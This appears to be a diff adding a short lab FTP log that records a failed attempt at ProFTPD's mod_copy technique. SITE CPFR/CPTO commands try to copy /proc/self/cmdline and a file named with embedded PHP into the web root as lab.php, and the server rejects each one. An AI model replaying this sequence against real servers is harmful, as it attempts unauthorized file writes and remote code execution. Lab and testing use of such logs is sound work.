@@ -1,0 +1,5 @@
+220 ProFTPD Server (lab ftp) [172.28.0.1]
+SITE CPFR /proc/self/cmdline -> 500 'SITE CPFR' not understood
+SITE CPTO /tmp/.<?php echo 'lab-marker';?> -> 500 'SITE CPTO' not understood
+SITE CPFR /tmp/.<?php echo 'lab-marker';?> -> 500 'SITE CPFR' not understood
+SITE CPTO /var/www/html/lab.php -> 500 'SITE CPTO' not understood
